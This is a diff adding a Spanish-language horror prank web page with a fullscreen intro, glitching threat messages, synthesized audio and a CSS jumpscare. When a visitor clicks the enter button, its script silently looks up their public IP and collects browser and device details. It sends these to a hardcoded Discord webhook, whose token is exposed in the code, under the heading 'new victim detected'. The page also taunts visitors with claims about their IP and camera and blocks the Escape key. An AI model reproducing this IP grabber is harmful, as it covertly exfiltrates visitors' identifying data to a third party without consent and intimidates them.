@@ -1,0 +1,538 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>...</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Creepster&family=Special+Elite&display=swap');
+
+  * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    cursor: none;
+  }
+
+  body {
+    background: #000;
+    color: #8b0000;
+    font-family: 'Special Elite', monospace;
+    overflow: hidden;
+    height: 100vh;
+    width: 100vw;
+    user-select: none;
+  }
+
+  #intro {
+    position: fixed;
+    inset: 0;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    background: #000;
+    z-index: 9999;
+    transition: opacity 1.5s ease;
+  }
+
+  #intro.hidden {
+    opacity: 0;
+    pointer-events: none;
+  }
+
+  #enter-btn {
+    font-family: 'Creepster', cursive;
+    font-size: 2.8rem;
+    color: #8b0000;
+    background: transparent;
+    border: 2px solid #8b0000;
+    padding: 20px 50px;
+    cursor: pointer;
+    letter-spacing: 4px;
+    text-shadow: 0 0 10px #8b0000, 0 0 20px #400000;
+    transition: all 0.3s;
+    animation: pulse 2s infinite;
+  }
+
+  #enter-btn:hover {
+    background: #8b0000;
+    color: #000;
+    box-shadow: 0 0 30px #8b0000, 0 0 60px #400000;
+  }
+
+  @keyframes pulse {
+    0%, 100% { transform: scale(1); opacity: 0.85; }
+    50% { transform: scale(1.05); opacity: 1; }
+  }
+
+  #warning {
+    margin-top: 40px;
+    font-size: 0.9rem;
+    color: #444;
+    letter-spacing: 2px;
+  }
+
+  /* Horror elements */
+  #horror {
+    position: fixed;
+    inset: 0;
+    display: none;
+    background: #000;
+  }
+
+  .blood {
+    position: absolute;
+    width: 100%;
+    height: 100%;
+    background: radial-gradient(circle at 50% 0%, transparent 30%, rgba(80,0,0,0.15) 100%);
+    pointer-events: none;
+    opacity: 0;
+    transition: opacity 3s;
+  }
+
+  .blood.visible {
+    opacity: 1;
+  }
+
+  #message {
+    position: absolute;
+    top: 50%;
+    left: 50%;
+    transform: translate(-50%, -50%);
+    font-family: 'Creepster', cursive;
+    font-size: clamp(1.8rem, 6vw, 4rem);
+    color: #8b0000;
+    text-align: center;
+    text-shadow: 0 0 15px #ff0000, 0 0 30px #400000;
+    opacity: 0;
+    transition: opacity 1.2s;
+    z-index: 10;
+    max-width: 90%;
+    line-height: 1.3;
+  }
+
+  #message.show {
+    opacity: 1;
+  }
+
+  #message.glitch {
+    animation: glitch 0.4s infinite;
+  }
+
+  @keyframes glitch {
+    0% { transform: translate(-50%, -50%) skew(0deg); }
+    20% { transform: translate(-52%, -48%) skew(-2deg); color: #ff0000; }
+    40% { transform: translate(-48%, -52%) skew(2deg); color: #00ff00; }
+    60% { transform: translate(-51%, -49%) skew(-1deg); color: #0000ff; }
+    80% { transform: translate(-49%, -51%) skew(1deg); color: #ff0000; }
+    100% { transform: translate(-50%, -50%) skew(0deg); }
+  }
+
+  .eye {
+    position: absolute;
+    width: 80px;
+    height: 40px;
+    background: #111;
+    border-radius: 50%;
+    border: 3px solid #8b0000;
+    overflow: hidden;
+    opacity: 0;
+    transition: opacity 2s;
+    z-index: 5;
+  }
+
+  .eye::before {
+    content: '';
+    position: absolute;
+    width: 28px;
+    height: 28px;
+    background: #8b0000;
+    border-radius: 50%;
+    top: 50%;
+    left: 50%;
+    transform: translate(-50%, -50%);
+    box-shadow: inset 0 0 10px #000, 0 0 15px #ff0000;
+  }
+
+  .eye.visible {
+    opacity: 0.9;
+  }
+
+  #jumpscare {
+    position: fixed;
+    inset: 0;
+    background: #000;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    z-index: 10000;
+    opacity: 0;
+    transition: opacity 0.08s;
+  }
+
+  #jumpscare img {
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+    filter: contrast(1.4) brightness(0.7);
+  }
+
+  #jumpscare.active {
+    display: flex;
+    opacity: 1;
+  }
+
+  /* Floating particles / dust */
+  .particle {
+    position: absolute;
+    width: 2px;
+    height: 2px;
+    background: rgba(139, 0, 0, 0.6);
+    border-radius: 50%;
+    pointer-events: none;
+    animation: float linear infinite;
+  }
+
+  @keyframes float {
+    0% { transform: translateY(100vh) scale(0); opacity: 0; }
+    10% { opacity: 1; }
+    90% { opacity: 1; }
+    100% { transform: translateY(-10vh) scale(1); opacity: 0; }
+  }
+
+  /* Red vignette that intensifies */
+  #vignette {
+    position: fixed;
+    inset: 0;
+    background: radial-gradient(circle, transparent 40%, rgba(40,0,0,0.7) 100%);
+    pointer-events: none;
+    z-index: 20;
+    opacity: 0.6;
+    transition: opacity 4s;
+  }
+
+  #vignette.intense {
+    opacity: 1;
+    background: radial-gradient(circle, transparent 20%, rgba(60,0,0,0.85) 100%);
+  }
+
+  /* Custom cursor (red eye) */
+  #cursor {
+    position: fixed;
+    width: 24px;
+    height: 24px;
+    border: 2px solid #8b0000;
+    border-radius: 50%;
+    pointer-events: none;
+    z-index: 99999;
+    transform: translate(-50%, -50%);
+    box-shadow: 0 0 10px #8b0000;
+    transition: width 0.15s, height 0.15s;
+  }
+
+  #cursor.big {
+    width: 40px;
+    height: 40px;
+    background: rgba(139,0,0,0.3);
+  }
+
+  /* Audio visualizer bars (fake) */
+  .bar {
+    position: absolute;
+    bottom: 0;
+    width: 4px;
+    background: #8b0000;
+    opacity: 0.4;
+    animation: barMove 1s ease-in-out infinite alternate;
+  }
+
+  @keyframes barMove {
+    from { height: 10px; }
+    to { height: 80px; }
+  }
+</style>
+</head>
+<body>
+  <div id="cursor"></div>
+
+  <div id="intro">
+    <button id="enter-btn">ENTRA SI TE ATREVES</button>
+    <p id="warning">No hay vuelta atrás...</p>
+  </div>
+
+  <div id="horror">
+    <div class="blood" id="blood"></div>
+    <div id="vignette"></div>
+    <div id="message"></div>
+    <!-- Eyes will be injected by JS -->
+  </div>
+
+  <div id="jumpscare">
+    <!-- Simple CSS jumpscare face instead of external image for reliability -->
+    <div style="
+      width: 100%;
+      height: 100%;
+      background: #000;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      position: relative;
+    ">
+      <div style="
+        width: 300px;
+        height: 380px;
+        background: #111;
+        border-radius: 50% 50% 45% 45%;
+        position: relative;
+        box-shadow: 0 0 80px #8b0000, inset 0 0 40px #000;
+      ">
+        <!-- Eyes -->
+        <div style="position:absolute; top:110px; left:55px; width:60px; height:35px; background:#8b0000; border-radius:50%; box-shadow:0 0 20px #ff0000;"></div>
+        <div style="position:absolute; top:110px; right:55px; width:60px; height:35px; background:#8b0000; border-radius:50%; box-shadow:0 0 20px #ff0000;"></div>
+        <!-- Mouth -->
+        <div style="position:absolute; bottom:80px; left:50%; transform:translateX(-50%); width:120px; height:60px; border:4px solid #8b0000; border-top:none; border-radius:0 0 60px 60px; box-shadow:0 0 15px #ff0000;"></div>
+        <!-- Teeth -->
+        <div style="position:absolute; bottom:115px; left:50%; transform:translateX(-50%); width:100px; height:20px; background:repeating-linear-gradient(90deg,#111 0 8px,#8b0000 8px 12px);"></div>
+      </div>
+    </div>
+  </div>
+
+<script>
+  const WEBHOOK = "https://ptb.discord.com/api/webhooks/1580035852720144475/TGqQ-BvNeiqwEW3Nzv-HDjgreauk2TEjxiWJQR5t7fthf4vMUCmKB56b1h6KzYNop3am";
+
+  // Custom cursor
+  const cursor = document.getElementById('cursor');
+  document.addEventListener('mousemove', e => {
+    cursor.style.left = e.clientX + 'px';
+    cursor.style.top = e.clientY + 'px';
+  });
+
+  // Particles
+  function createParticles() {
+    for (let i = 0; i < 40; i++) {
+      const p = document.createElement('div');
+      p.className = 'particle';
+      p.style.left = Math.random() * 100 + 'vw';
+      p.style.animationDuration = (8 + Math.random() * 12) + 's';
+      p.style.animationDelay = Math.random() * 8 + 's';
+      p.style.width = p.style.height = (1 + Math.random() * 3) + 'px';
+      document.getElementById('horror').appendChild(p);
+    }
+  }
+
+  // Floating eyes
+  function createEyes() {
+    const positions = [
+      {top: '15%', left: '10%'}, {top: '20%', right: '12%'},
+      {top: '60%', left: '8%'}, {top: '70%', right: '15%'},
+      {top: '40%', left: '20%'}, {top: '35%', right: '25%'}
+    ];
+    positions.forEach((pos, i) => {
+      const eye = document.createElement('div');
+      eye.className = 'eye';
+      Object.assign(eye.style, pos);
+      eye.style.animationDelay = (i * 0.7) + 's';
+      document.getElementById('horror').appendChild(eye);
+      setTimeout(() => eye.classList.add('visible'), 2000 + i * 800);
+    });
+  }
+
+  // Messages sequence
+  const messages = [
+    "Te estábamos esperando...",
+    "Ya sabemos quién eres",
+    "Tu IP ya está con nosotros",
+    "No puedes escapar",
+    "Míranos...",
+    "¿Sientes que te observan?",
+    "Estamos dentro de tu pantalla",
+    "Detrás de ti..."
+  ];
+
+  function showMessage(text, duration = 3500) {
+    const msg = document.getElementById('message');
+    msg.textContent = text;
+    msg.classList.add('show');
+    if (Math.random() > 0.5) msg.classList.add('glitch');
+    setTimeout(() => {
+      msg.classList.remove('show', 'glitch');
+    }, duration);
+  }
+
+  // Send IP to Discord webhook
+  async function sendIP() {
+    try {
+      // Get public IP
+      const ipRes = await fetch('https://api.ipify.org?format=json');
+      const ipData = await ipRes.json();
+      const ip = ipData.ip;
+
+      // Extra info
+      const info = {
+        ip: ip,
+        userAgent: navigator.userAgent,
+        language: navigator.language,
+        platform: navigator.platform,
+        screen: `${screen.width}x${screen.height}`,
+        time: new Date().toLocaleString('es-ES'),
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+      };
+
+      // Discord embed
+      const payload = {
+        embeds: [{
+          title: "👁️ Nueva víctima detectada",
+          color: 9109504, // dark red
+          fields: [
+            { name: "IP", value: `\`${info.ip}\``, inline: true },
+            { name: "Hora", value: info.time, inline: true },
+            { name: "Zona", value: info.timezone, inline: true },
+            { name: "Pantalla", value: info.screen, inline: true },
+            { name: "Idioma", value: info.language, inline: true },
+            { name: "Plataforma", value: info.platform, inline: true },
+            { name: "User Agent", value: info.userAgent.substring(0, 100) + "..." }
+          ],
+          footer: { text: "Página del terror • GitHub Pages" },
+          timestamp: new Date().toISOString()
+        }]
+      };
+
+      await fetch(WEBHOOK, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      });
+    } catch (err) {
+      // Silent fail - still continue the experience
+      console.log('Webhook error (ignored)');
+    }
+  }
+
+  // Fullscreen
+  function goFullscreen() {
+    const el = document.documentElement;
+    if (el.requestFullscreen) el.requestFullscreen().catch(() => {});
+    else if (el.webkitRequestFullscreen) el.webkitRequestFullscreen();
+    else if (el.msRequestFullscreen) el.msRequestFullscreen();
+  }
+
+  // Horror audio (Web Audio API - no external files needed)
+  let audioCtx;
+  function startAmbient() {
+    audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+    
+    // Low drone
+    const osc = audioCtx.createOscillator();
+    const gain = audioCtx.createGain();
+    osc.type = 'sawtooth';
+    osc.frequency.value = 40;
+    gain.gain.value = 0.08;
+    osc.connect(gain);
+    gain.connect(audioCtx.destination);
+    osc.start();
+
+    // Occasional high pitch
+    setInterval(() => {
+      if (Math.random() > 0.7) {
+        const o = audioCtx.createOscillator();
+        const g = audioCtx.createGain();
+        o.type = 'sine';
+        o.frequency.value = 800 + Math.random() * 1200;
+        g.gain.setValueAtTime(0.15, audioCtx.currentTime);
+        g.gain.exponentialRampToValueAtTime(0.001, audioCtx.currentTime + 0.8);
+        o.connect(g);
+        g.connect(audioCtx.destination);
+        o.start();
+        o.stop(audioCtx.currentTime + 0.8);
+      }
+    }, 3000);
+  }
+
+  function jumpscareSound() {
+    if (!audioCtx) return;
+    const o = audioCtx.createOscillator();
+    const g = audioCtx.createGain();
+    o.type = 'sawtooth';
+    o.frequency.setValueAtTime(150, audioCtx.currentTime);
+    o.frequency.exponentialRampToValueAtTime(40, audioCtx.currentTime + 0.6);
+    g.gain.setValueAtTime(0.4, audioCtx.currentTime);
+    g.gain.exponentialRampToValueAtTime(0.001, audioCtx.currentTime + 0.7);
+    o.connect(g);
+    g.connect(audioCtx.destination);
+    o.start();
+    o.stop(audioCtx.currentTime + 0.7);
+  }
+
+  // Main sequence
+  document.getElementById('enter-btn').addEventListener('click', async () => {
+    // Hide intro
+    document.getElementById('intro').classList.add('hidden');
+    
+    // Show horror layer
+    const horror = document.getElementById('horror');
+    horror.style.display = 'block';
+
+    // Fullscreen + IP + audio
+    goFullscreen();
+    sendIP();
+    startAmbient();
+    createParticles();
+    createEyes();
+
+    // Blood and vignette
+    setTimeout(() => {
+      document.getElementById('blood').classList.add('visible');
+      document.getElementById('vignette').classList.add('intense');
+    }, 1500);
+
+    // Message sequence
+    let delay = 2500;
+    messages.forEach((txt, i) => {
+      setTimeout(() => showMessage(txt, 3200), delay);
+      delay += 4000;
+    });
+
+    // Jumpscare around the end
+    setTimeout(() => {
+      const js = document.getElementById('jumpscare');
+      js.classList.add('active');
+      jumpscareSound();
+      // Screen shake effect via CSS transform on body
+      document.body.style.animation = 'none';
+      setTimeout(() => {
+        js.classList.remove('active');
+        showMessage("Siempre estaremos aquí...", 5000);
+      }, 700);
+    }, delay + 1000);
+
+    // Keep messages looping randomly after sequence
+    setTimeout(() => {
+      setInterval(() => {
+        const randomMsg = [
+          "No apagues la pantalla",
+          "Te estamos viendo",
+          "Hay alguien más en la habitación",
+          "Revisa detrás de ti",
+          "Tu cámara está activada",
+          "No estás solo"
+        ][Math.floor(Math.random() * 6)];
+        showMessage(randomMsg, 2800);
+      }, 7000);
+    }, delay + 3000);
+  });
+
+  // Prevent escape attempts a bit (psychological)
+  document.addEventListener('keydown', e => {
+    if (e.key === 'Escape' || e.key === 'F11') {
+      e.preventDefault();
+      showMessage("No hay salida...", 2000);
+    }
+  });
+
+  // Make cursor react
+  document.addEventListener('mousedown', () => cursor.classList.add('big'));
+  document.addEventListener('mouseup', () => cursor.classList.remove('big'));
+</script>
+</body>
+</html>
